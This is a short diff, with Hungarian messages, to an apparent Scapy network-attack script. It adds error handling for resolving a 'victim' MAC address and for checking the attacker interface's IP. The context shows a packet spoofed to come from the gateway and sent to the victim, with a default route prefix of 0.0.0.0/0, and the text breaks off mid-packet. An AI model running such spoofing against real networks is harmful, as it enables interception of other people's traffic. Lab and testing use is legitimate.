@@ -17,6 +17,9 @@ from _common import pick_iface, mac_of, ip_of, ensure_utf8_stdout, ensure_privil
 
 def resolve(ip, iface):
     ans, _ = arping(ip, iface=iface, verbose=0)
+    if not ans:
+        raise ValueError(f"Nem sikerült feloldani a(z) {ip} MAC-címét — "
+                         f"ellenőrizd az interfészt és a VLAN-t.")
     return ans[0][1].src
 
 def main():
@@ -32,8 +35,16 @@ def main():
         sys.exit(1)
     prefix = sys.argv[4] if len(sys.argv) > 4 else "0.0.0.0/0"
     conf.iface = iface
-    vmac = resolve(victim, iface)
-    att_ip = ip_of(iface) or "172.16.10.66"
+    try:
+        vmac = resolve(victim, iface)
+    except ValueError as e:
+        print(f"[HIBA] {e}", file=sys.stderr)
+        sys.exit(1)
+    att_ip = ip_of(iface)
+    if not att_ip or att_ip == "0.0.0.0":
+        print("[HIBA] A támadó interfésznek nincs érvényes IPv4 címe "
+              "(0.0.0.0) — ellenőrizd a hálózati beállításokat.", file=sys.stderr)
+        sys.exit(1)
     target_ip = prefix.split("/")[0]
     pkt = (Ether(src=mac_of(iface), dst=vmac) /
            IP(src=gateway, dst=victim) /              # "a gateway-től"
